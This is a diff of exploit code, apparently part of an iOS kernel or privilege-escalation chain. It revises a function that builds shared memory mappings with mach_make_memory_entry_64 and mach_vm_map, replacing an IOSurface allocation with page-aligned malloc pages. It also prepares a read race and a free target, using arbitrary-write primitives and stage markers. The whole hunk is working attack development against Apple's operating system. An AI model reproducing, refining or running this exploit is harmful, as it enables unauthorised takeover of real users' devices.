@@ -942,22 +942,14 @@
   }
   function create_physically_contiguous_mapping(port, address, size) {
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0"
-    let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
-    let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
-    CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
-    let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
-    CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
-    let surface = IOSurfaceCreate(dict);
-    CFRelease(dict);
-    if (surface == 0n) {
-      LOG("[-] IOSurfaceCreate failed!!!");
-      exit(0n);
-    }
+    // Use malloc pages as backing (writable in MPD), then mach_vm_map for proper vm_map_entry
+    let alloc_size = size + PAGE_SIZE;
+    let raw_mem = malloc(alloc_size);
+    let surface_mem = (raw_mem + PAGE_SIZE - 1n) & ~(PAGE_SIZE - 1n); // page-align
+    memset_pattern8(surface_mem, get_bigint_addr(random_marker), size);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0"
-    let physical_mapping_address = IOSurfaceGetBaseAddress(surface);
-    LOG("[+] physical_mapping_address: " + physical_mapping_address.hex());
     let memory_object = new_bigint();
-    let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
+    let kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), surface_mem, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
       LOG("[-] mach_make_memory_entry_64 failed!!!");
       exit(0n);
@@ -966,11 +958,10 @@
     let new_mapping_address = new_bigint();
     kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
     if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map for pc_address failed!!!");
+      LOG("[-] mach_vm_map for pc_address failed: " + kr.hex());
       exit(0n);
     }
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3034000000n); // "CPM04\0\0\0"
-    CFRelease(surface);
     uwrite64(port, memory_object);
     uwrite64(address, new_mapping_address);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3035000000n); // "CPM05\0\0\0"
@@ -982,21 +973,7 @@
     LOG("[+] pc_address: " + pc_address.hex());
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
     uwrite64(_marker_surface + 0x3F20n, pc_address);
-    // PurpleGfxMem pages can't be written via user-space (memset_pattern8 hangs).
-    // Use mach_vm_write (kernel-level) to initialize pc_address with random_marker.
-    uwrite64(_marker_surface + 0x3F08n, 0x4950576d31000000n); // "IPWm1\0\0" — before malloc
-    let init_buf = malloc(pc_size);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950576d32000000n); // "IPWm2\0\0" — after malloc
-    memset_pattern8(init_buf, get_bigint_addr(random_marker), pc_size);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950576d33000000n); // "IPWm3\0\0" — after memset
-    let kr = mach_vm_write(mach_task_self(), pc_address, init_buf, pc_size);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950576d34000000n); // "IPWm4\0\0" — after mach_vm_write
-    uwrite64(_marker_surface + 0x3F10n, kr);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_write to pc_address failed: " + kr.hex());
-      exit(0n);
-    }
-    free(init_buf);
+    memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
     uwrite64(_marker_surface + 0x3F08n, 0x4950573032000000n); // "IPW02\0\0\0" — after init
     free_target = pc_address;
     free_target_size = pc_size;
@@ -1017,7 +994,7 @@
     uwrite64(iov + 0x00n, pc_address + 0x3f00n);
     uwrite64(iov + 0x08n, offset + size);
     uwrite64(buffer, random_marker);
-    mach_vm_write(mach_task_self(), pc_address + 0x3f00n + offset, pc_marker_buf, 0x8n);
+    uwrite64(pc_address + 0x3f00n + offset, random_marker);
     let read_race_succeeded = false;
     let w = 0n;
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
